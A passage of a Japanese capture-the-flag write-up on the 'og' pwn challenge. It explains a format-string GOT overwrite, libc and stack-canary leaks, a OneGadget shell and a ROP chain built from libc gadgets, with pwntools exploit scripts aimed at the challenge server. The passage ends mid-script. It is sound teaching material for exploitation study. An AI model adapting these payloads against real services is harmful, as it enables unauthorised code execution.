+l1 <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"0x7f4dfd768d90\x90\x90\x90\x90\x90\x18@@kill $PPID; Enter your name: "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+l2 <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"\x90\x90\x90\x90\x90\x18@@kill $PPID; Enter your name: "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+leaked_libc_main_ret <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">int</span><span style="color:var(--astro-code-token-punctuation)">(r[</span><span style="color:var(--astro-code-token-keyword)">-</span><span style="color:var(--astro-code-token-punctuation)">l1:</span><span style="color:var(--astro-code-token-keyword)">-</span><span style="color:var(--astro-code-token-punctuation)">l2].</span><span style="color:var(--astro-code-token-function)">decode</span><span style="color:var(--astro-code-token-punctuation)">(),</span><span style="color:var(--astro-code-token-constant)">16</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+leaked_libc_base <span style="color:var(--astro-code-token-keyword)">=</span> leaked_libc_main_ret <span style="color:var(--astro-code-token-keyword)">-</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">029d90</span>
+<span style="color:var(--astro-code-token-function)">print</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">hex</span><span style="color:var(--astro-code-token-punctuation)">(leaked_libc_main_ret))</span>
+
+<span style="color:var(--astro-code-token-comment)"># Second stage</span>
+payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">fmtstr_payload</span><span style="color:var(--astro-code-token-punctuation)">(offset</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">6</span><span style="color:var(--astro-code-token-punctuation)">, writes</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-punctuation)">{elf.got[</span><span style="color:var(--astro-code-token-string-expression)">"__stack_chk_fail"</span><span style="color:var(--astro-code-token-punctuation)">]:leaked_libc_base</span><span style="color:var(--astro-code-token-keyword)">+0x</span><span style="color:var(--astro-code-token-constant)">ebc85</span><span style="color:var(--astro-code-token-punctuation)">},write_size</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)">"short"</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
+
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">clean</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">interactive</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+</code></pre>
+<p>First stage では、ハンドメイドしたペイロードを使用して <code>__stack_chk_fail</code> の GOT が指すアドレスを go 関数の呼び出しアドレスにオーバーライドするとともに、<code>__libc_start_main_ret </code> アドレスのリークを同時に行っています。</p>
+<p>ここで fmtstr_payload ではなくハンドメイドしたペイロードを使用している理由は、fmtstr_payload で生成したペイロードに任意のフォーマット文字(<code>%15$p</code>)を連結するのが面倒だからです。</p>
+<p>fmtstr_payload で生成したペイロードの前に <code>%15$p</code> を連結した場合、スタック位置や出力文字数、パディングなどを調整しなくてはいけなくなるので、ハンドメイドする場合と大きく手間が変わらなくなってしまいます。</p>
+<p>また、fmtstr_payload で生成したペイロードには基本的に <code>\x00</code> が含まれるため、printf 関数はそれ以降の文字を出力できず、ペイロードの後ろに <code>%15$p</code> を連結してもアドレスのリークなどを行うことができません。</p>
+<p>そのため、First stage では fmtstr_payload  ではなくハンドメイドしたペイロードを使用して GOT オーバーライドと libc アドレスのリークを同時に行っています。</p>
+<p>続く Second stage では、リークしたアドレスから求めた libc ベースアドレスに OneGadget のオフセット 0xebc85 を加算したアドレスを <code>__stack_chk_fail</code> の GOT が指すアドレスに埋め込んでいます。(one_gadget が出力した 1 つめのアドレスは条件を見たさなかったので 2 番目の 0xebc85 を使用しています)</p>
+<p>ちなみに、ここで <code>write_size="short"</code> を指定しているのは、既定値の Byte のままだとペイロードのサイズが 0x78 になってしまい、入力サイズ制限の 0x42 バイトを超過するためです。</p>
+<p><code>write_size="short"</code> を指定することで、ペイロードのサイズは 0x40 バイトに削減することができます。</p>
+<p>このスクリプトを実行すると、Second stage で <code>__stack_chk_fail</code> の GOT が指すアドレスに埋め込んだ OneGadget RCE が発火し、Shell を取得できます。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240604225303804.png" alt="image-20240604225303804"></p>
+<h3 id="おまけfmtstr_payload--のペイロードに任意のフォーマット文字を連結する">おまけ：fmtstr_payload  のペイロードに任意のフォーマット文字を連結する</h3>
+<p>もちろん、fmtstr_payload  で生成したペイロードに任意のフォーマット文字を連結すること自体は可能です。</p>
+<p>今回の問題バイナリの場合、以下のスクリプトでペイロードを作成することで、libc アドレスのリークと GOT オーバーライドを同時に行うことができます。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python">payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"%15$pAAA"</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">fmtstr_payload</span><span style="color:var(--astro-code-token-punctuation)">(offset</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">7</span><span style="color:var(--astro-code-token-punctuation)">, numbwritten</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">17</span><span style="color:var(--astro-code-token-punctuation)">, writes</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-punctuation)">{elf.got[</span><span style="color:var(--astro-code-token-string-expression)">"__stack_chk_fail"</span><span style="color:var(--astro-code-token-punctuation)">]:</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">401196</span><span style="color:var(--astro-code-token-punctuation)">},write_size</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)">"short"</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+</code></pre>
+<p>ここでは、スタック位置の調整のためにパディングを含めて 8 バイト分の文字列 <code>b"%15$pAAA"</code> を fmtstr_payload で生成したペイロードに連結しています。</p>
+<p><code>%15</code> を連結したことでスタック位置が 8 バイト分ずれるので、offset を 6 から 7 に変更しています。</p>
+<p>そして、<code>b"%15$pAAA"</code> が先に <code>0x7f4dfd768d90AAA</code> という 17 文字を出力することが期待されるので、numbwritten 引数に 17 を設定しています。</p>
+<p>これによって、少し手間はかかりますが fmtstr_payload  で生成したペイロードに任意のフォーマット文字を連結することができました。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">'%15$pAAA</span><span style="color:var(--astro-code-token-constant)">%4485c</span><span style="color:var(--astro-code-token-string-expression)">%11$lln</span><span style="color:var(--astro-code-token-constant)">%170c</span><span style="color:var(--astro-code-token-string-expression)">%12$hhnaaaabaa\x18@@\x00\x00\x00\x00\x00\x1a@@\x00\x00\x00\x00\x00'</span>
+</code></pre>
+<p>ちなみに、<code>write_size="short"</code> を追加しているのは、Second stage のペイロードと同じく、0x42 バイトの入力制限に対応するための調整が理由です。</p>
+<h2 id="rop-と-canary-bypass-の実践">ROP と Canary Bypass の実践</h2>
+<p>解法 1 にて OneGadget を使用して Shell と Flag は取得できたものの、ここからは別解として ROP による Shell の取得を試してみようと思います。</p>
+<p>ROP を行うためには、大きく以下のステップをこなす必要があります。</p>
+<ol>
+<li>Canary が存在する場合、Canary をバイパスする</li>
+<li>必要に応じて libc のバージョンとベースアドレスをリークする</li>
+<li>エクスプロイトのための ROP チェーンを構築する</li>
+<li>入力制限を突破してエクスプロイトをスタックに埋め込む</li>
+</ol>
+<p>この項では、同じ og バイナリをテーマに上記の各ステップを実践していきます。</p>
+<h3 id="canary-bypass-を行う">Canary Bypass を行う</h3>
+<p>まずは Canary Bypass を行います。</p>
+<p>すでに FSB の項で Canary のリークは実践済みですが、一応 libc アドレスと Canary を同時にリークさせつつ GOT オーバーライドできるように調整した以下のペイロードを新たに作成します。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python">payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"%15$p %33$pAAAAA"</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">fmtstr_payload</span><span style="color:var(--astro-code-token-punctuation)">(offset</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">8</span><span style="color:var(--astro-code-token-punctuation)">, numbwritten</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">38</span><span style="color:var(--astro-code-token-punctuation)">, writes</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-punctuation)">{elf.got[</span><span style="color:var(--astro-code-token-string-expression)">"__stack_chk_fail"</span><span style="color:var(--astro-code-token-punctuation)">]:</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">401196</span><span style="color:var(--astro-code-token-punctuation)">},write_size</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)">"short"</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+</code></pre>
+<p>Canary のリークのためのフォーマット文字を <code>%33$p</code> としているのは、前の項で見た通り go 関数内のスタックを破壊すると同時に 1 回の FSB の悪用で完全な Canary をリークするため、より下位のスタックに埋め込まれた Canary をリークさせているためです。</p>
+<p>2 回目に呼び出される go 関数で送り込むペイロードで、ここでリークした Canary が RBP-0x8 の位置に来るようにペイロードを調整すると、Canary を破壊せずに BoF を起こすことができます。</p>
+<p>実際に、以下のようにペイロードを調整すると、Canary を破壊せずにリターンアドレスを侵害できるようになりました。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python">target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">recvuntil</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"Enter your name: "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"%15$p %33$pAAAAA"</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">fmtstr_payload</span><span style="color:var(--astro-code-token-punctuation)">(offset</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">8</span><span style="color:var(--astro-code-token-punctuation)">, numbwritten</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">38</span><span style="color:var(--astro-code-token-punctuation)">, writes</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-punctuation)">{elf.got[</span><span style="color:var(--astro-code-token-string-expression)">"__stack_chk_fail"</span><span style="color:var(--astro-code-token-punctuation)">]:</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">401196</span><span style="color:var(--astro-code-token-punctuation)">},write_size</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)">"short"</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
+
+r <span style="color:var(--astro-code-token-keyword)">=</span> target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">recvuntil</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"Enter your name: "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+l <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"Gotta go. See you around, 0x7ffff7dafd90 0x952782961e0ba900"</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+leaked_libc_main_ret <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">int</span><span style="color:var(--astro-code-token-punctuation)">(r[:l].</span><span style="color:var(--astro-code-token-function)">decode</span><span style="color:var(--astro-code-token-punctuation)">().</span><span style="color:var(--astro-code-token-function)">split</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">" "</span><span style="color:var(--astro-code-token-punctuation)">)[</span><span style="color:var(--astro-code-token-constant)">5</span><span style="color:var(--astro-code-token-punctuation)">],</span><span style="color:var(--astro-code-token-constant)">16</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+leaked_libc_base <span style="color:var(--astro-code-token-keyword)">=</span> leaked_libc_main_ret <span style="color:var(--astro-code-token-keyword)">-</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">029d90</span>
+leaked_canary <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">int</span><span style="color:var(--astro-code-token-punctuation)">(r[:l].</span><span style="color:var(--astro-code-token-function)">decode</span><span style="color:var(--astro-code-token-punctuation)">().</span><span style="color:var(--astro-code-token-function)">split</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">" "</span><span style="color:var(--astro-code-token-punctuation)">)[</span><span style="color:var(--astro-code-token-constant)">6</span><span style="color:var(--astro-code-token-punctuation)">],</span><span style="color:var(--astro-code-token-constant)">16</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"A"</span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">30</span><span style="color:var(--astro-code-token-keyword)">-0x</span><span style="color:var(--astro-code-token-constant)">8</span><span style="color:var(--astro-code-token-punctuation)">) </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-punctuation)"> </span><span style="color:var(--astro-code-token-function)">p64</span><span style="color:var(--astro-code-token-punctuation)">(leaked_canary) </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-punctuation)"> </span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"B"</span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">42</span><span style="color:var(--astro-code-token-keyword)">-0x</span><span style="color:var(--astro-code-token-constant)">30</span><span style="color:var(--astro-code-token-punctuation)">))</span>
+</code></pre>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240610211903172.png" alt="image-20240610211903172"></p>
+<h3 id="rop-gadget-を集める">ROP Gadget を集める</h3>
+<p>今回は NX が有効化されているので、実行可能なメモリ領域に直接コードを埋め込むことができません。</p>
+<p>そのため、NX を回避しつつ BoF を悪用して RCE を行うための方法として ROP を検討します。</p>
+<p>ROP は通常、ROP Gadget と呼ばれる ret で終わる命令セットをつなげた ROP Chain を構築することで行われます。</p>
+<p>スタックに書き込まれた ROP Chain が順に呼び出されていくことで、最終的に任意のコードを実行することができます。</p>
+<p>多くの場合、ROP Chain では任意の値を引数に仕込んだ状態で system など、何らかの関数を実行することで Shell の取得を試みます。</p>
+<p>この際、非常に便利な Gadget は x64 規約で引数に使用される RDI、RSI などのレジスタにスタックから値を送り込むことができる <code>pop rdi ; ret</code> や <code>pop rsi ; ret</code> などです。</p>
+<p>このような Gadget は従来では <code>__libc_csu_init</code> 関数に含まれていたため容易に利用できましたが、今回のバイナリのように glibc 2.34 以降の環境で動的リンクによってコンパイルされたバイナリの場合、<code>__libc_csu_init</code> 関数自体が存在しなくなるためにこの Gadget を利用できなくなっています。</p>
+<p>実際に、適当な C のコードを glibc 2.34 以降の環境とそれ以前の環境で同じようにコンパイルしてみると、glibc 2.34 以降の環境では <code>pop rdi ; ret</code> のような Gadget が存在しないことを確認できます。</p>
+<p>▼ glibc 2.34 未満の環境でコンパイルしたバイナリ</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240612222134799.png" alt="image-20240612222134799"></p>
+<p>▼ glibc 2.34 以降の環境でコンパイルしたバイナリ</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240612222258852.png" alt="image-20240612222258852"></p>
+<p>このあたりの変更の詳細は以下の記事に詳しくまとめられていて非常に参考になります。</p>
+<p>参考：<a href="https://hackmd.io/@t3mp/r1zt00V1j?utm_source=preview-mode&amp;utm_medium=rec">glibc code reading 〜なぜ俺達のglibcは後方互換を捨てたのか〜 - HackMD</a></p>
+<p>とにかく、今回の問題バイナリは glibc 2.34 以降の環境でコンパイルされており、<code>pop rdi ; ret</code> や <code>pop rsi ; ret</code> などの Gadget がバイナリ本体に存在しなかったため、Shell を取得可能な ROP を構成することが容易ではありません。</p>
+<p>このような状況における回避策の 1 つとして、リークした libc のアドレスからライブラリのバージョンを特定し、共有ライブラリ内の Gadget を使って ROP を成立させる方法があります。</p>
+<p>実際に、すでにコンテナから抽出済みの、今回の問題サーバが使用するライブラリファイルに埋め込まれた Gadget を探索すると、主要な操作を行う際に使用する多くの Gadget を見つけることができます。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240612223621000.png" alt="image-20240612223621000"></p>
+<p>そのため、今回はこのライブラリファイルから ROP Chain に使えそうな Gadget を集めていきたいと思います。</p>
+<p>典型的かつ最もシンプルな ROP Chain の 1 つは以下のようなものかと思います。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">payload</span> <span style="color:var(--astro-code-token-string)">+=</span> <span style="color:var(--astro-code-token-string)">flat</span>(
+    <span style="color:var(--astro-code-token-function)">pop_rdi_ret,</span>
+    <span style="color:var(--astro-code-token-function)">binsh_addr,</span>
+    <span style="color:var(--astro-code-token-function)">system_addr</span>
+)
+</code></pre>
+<p>そのため、ropr などのツールを使用すると、ライブラリファイルから上記の ROP Chain に必要な Gadget は容易に取得できます。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python">pop_rdi_ret <span style="color:var(--astro-code-token-keyword)">=</span> leaked_libc_base <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">1bbea1</span>
+binsh_addr <span style="color:var(--astro-code-token-keyword)">=</span> leaked_libc_base <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">1d8678</span>
+ret <span style="color:var(--astro-code-token-keyword)">=</span> leaked_libc_base <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">1bc065</span>
+system_addr <span style="color:var(--astro-code-token-keyword)">=</span> leaked_libc_base <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">50d70</span>
+</code></pre>
+<h3 id="入力の制約を回避する">入力の制約を回避する</h3>
+<p>しかし、ここで問題になるのは、go 関数では入力可能なバイト数が 0x42 に制限されている点です。</p>
+<p>Canary と Saved RBP を含むサイズが 0x30+0x8 なので、BoF に利用できる領域がたった 10 バイトしかありません。</p>
+<p>これでは ROP Chain を埋め込むことができないので、入力の制約を回避するアプローチを取る必要があります。</p>
+<p>今回 go 関数の BoF で実行できる ROP Gadget は 1 つだけです。</p>
+<p>この場合、OneGadget RCE のように 1 回の呼び出しで Shell を取得可能な Gadget を探すか、ROP Chain を構築するために十分なバッファを確保してそこにジャンプするといった回避方法があります。</p>
+<p>すでに確認している通り今回は GOT オーバーライドによって Canary が破壊された場合にもう 1 度 go 関数を呼び出されるようになっています。</p>
+<p>これを利用して、以下のように前の go 関数が確保したスタック領域を ROP Chain の格納先として使用できそうです。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-keyword)">|</span> $RBP<span style="color:var(--astro-code-token-string)">-0x30</span> <span style="color:var(--astro-code-token-keyword)">|</span>
+<span style="color:var(--astro-code-token-keyword)">|</span> $RBP<span style="color:var(--astro-code-token-string)">-0x28</span> <span style="color:var(--astro-code-token-keyword)">|</span>
+<span style="color:var(--astro-code-token-keyword)">|</span> $RBP<span style="color:var(--astro-code-token-string)">-0x20</span> <span style="color:var(--astro-code-token-keyword)">|</span>
+<span style="color:var(--astro-code-token-keyword)">|</span> $RBP<span style="color:var(--astro-code-token-string)">-0x18</span> <span style="color:var(--astro-code-token-keyword)">|</span>
+<span style="color:var(--astro-code-token-keyword)">|</span> $RBP<span style="color:var(--astro-code-token-string)">-0x10</span> <span style="color:var(--astro-code-token-keyword)">|</span>
+<span style="color:var(--astro-code-token-keyword)">|</span> $RBP<span style="color:var(--astro-code-token-string)">-0x8</span>  <span style="color:var(--astro-code-token-keyword)">|</span> <span style="color:var(--astro-code-token-keyword)">&lt;</span><span style="color:var(--astro-code-token-function)">-</span> <span style="color:var(--astro-code-token-string)">Canary</span>
+<span style="color:var(--astro-code-token-keyword)">|</span> $RBP<span style="color:var(--astro-code-token-string)">-0x0</span>  <span style="color:var(--astro-code-token-keyword)">|</span> <span style="color:var(--astro-code-token-keyword)">&lt;</span><span style="color:var(--astro-code-token-function)">-</span> <span style="color:var(--astro-code-token-string)">Saved</span> <span style="color:var(--astro-code-token-string)">RBP</span>
+<span style="color:var(--astro-code-token-keyword)">|</span> $RBP<span style="color:var(--astro-code-token-string)">+0x8</span>  <span style="color:var(--astro-code-token-keyword)">|</span> <span style="color:var(--astro-code-token-keyword)">&lt;</span><span style="color:var(--astro-code-token-function)">-</span> <span style="color:var(--astro-code-token-string)">Return</span> <span style="color:var(--astro-code-token-string)">Address</span>
+<span style="color:var(--astro-code-token-keyword)">|</span> $RBP<span style="color:var(--astro-code-token-string)">+0x10</span> <span style="color:var(--astro-code-token-keyword)">|</span> <span style="color:var(--astro-code-token-keyword)">&lt;</span><span style="color:var(--astro-code-token-function)">-</span> <span style="color:var(--astro-code-token-string)">前の</span> <span style="color:var(--astro-code-token-string)">go</span> <span style="color:var(--astro-code-token-string)">関数の</span> $RBP<span style="color:var(--astro-code-token-string)">-0x30</span>(<span style="color:var(--astro-code-token-function)">2</span> <span style="color:var(--astro-code-token-string)">バイトのみオーバーフロー可能</span>
+<span style="color:var(--astro-code-token-keyword)">|</span> $RBP<span style="color:var(--astro-code-token-string)">+0x18</span> <span style="color:var(--astro-code-token-keyword)">|</span> <span style="color:var(--astro-code-token-keyword)">&lt;</span><span style="color:var(--astro-code-token-function)">-</span> <span style="color:var(--astro-code-token-string)">前の</span> <span style="color:var(--astro-code-token-string)">go</span> <span style="color:var(--astro-code-token-string)">関数の</span> $RBP<span style="color:var(--astro-code-token-string)">-0x28</span>
+</code></pre>
+<p>唯一のハードルとして、go 関数で BoF を利用して Return Address に ROP Gadget を埋め込んだ場合、次のスタック(前の go 関数の $RBP-0x30) のうち 2 バイトの値が破壊されてしまう点があります。</p>
+<p>このスタックの破壊によって、前の go 関数のスタック領域に埋め込んだ ROP Chain を悪用するために、邪魔な <code>$RBP+0x10</code> のスタックをスキップする工夫が必要になります。</p>
+<p>例えば今回のバイナリの場合は適当な pop 命令を含む Gadget を実行することでこのスタックをスタックトップから排除することで $RBP+0x18 以降に埋め込んだ ROP Chain を実行できるようになり、この制約を回避できます。</p>
+<h3 id="解法-2rop-で-shell-を取得する">解法 2：ROP で Shell を取得する</h3>
+<p>この方法で入力の制約を回避し、$RBP+0x18 以降に埋め込んだ ROP Chain を実行するペイロードを用意しました。</p>
+<p>これをスクリプト化すると以下のようになります。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">from</span> pwn <span style="color:var(--astro-code-token-keyword)">import</span> <span style="color:var(--astro-code-token-keyword)">*</span>
+
+<span style="color:var(--astro-code-token-comment)"># Set context</span>
+<span style="color:var(--astro-code-token-comment)"># context.log_level = "debug"</span>
+context<span style="color:var(--astro-code-token-punctuation)">.</span>arch <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"amd64"</span>
+context<span style="color:var(--astro-code-token-punctuation)">.</span>endian <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"little"</span>
+context<span style="color:var(--astro-code-token-punctuation)">.</span>word_size <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">64</span>
+
+<span style="color:var(--astro-code-token-comment)"># Set target</span>
+TARGET_PATH <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"./og"</span>
+elf <span style="color:var(--astro-code-token-keyword)">=</span> context<span style="color:var(--astro-code-token-punctuation)">.</span>binary <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">ELF</span><span style="color:var(--astro-code-token-punctuation)">(TARGET_PATH)</span>
+
+target <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">remote</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"challs.actf.co"</span><span style="color:var(--astro-code-token-punctuation)">, </span><span style="color:var(--astro-code-token-constant)">31312</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+
+<span style="color:var(--astro-code-token-comment)"># Exploit</span>
+<span style="color:var(--astro-code-token-comment)"># First stage</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">recvuntil</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"Enter your name: "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+<span style="color:var(--astro-code-token-comment)"># payload = b"%64c%11$hn%4438c%10$hn%15$p" + b"\x90"*5 + p64(0x404018) + p64(0x40401a)</span>
+payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"%15$p %33$pAAAAA"</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">fmtstr_payload</span><span style="color:var(--astro-code-token-punctuation)">(offset</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">8</span><span style="color:var(--astro-code-token-punctuation)">, numbwritten</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">38</span><span style="color:var(--astro-code-token-punctuation)">, writes</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-punctuation)">{elf.got[</span><span style="color:var(--astro-code-token-string-expression)">"__stack_chk_fail"</span><span style="color:var(--astro-code-token-punctuation)">]:</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">401196</span><span style="color:var(--astro-code-token-punctuation)">},write_size</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)">"short"</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
+
+r <span style="color:var(--astro-code-token-keyword)">=</span> target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">recvuntil</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"Enter your name: "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+l <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"Gotta go. See you around, 0x7ffff7dafd90 0x952782961e0ba900"</span><span style="color:var(--astro-code-token-punctuation)">)</span>
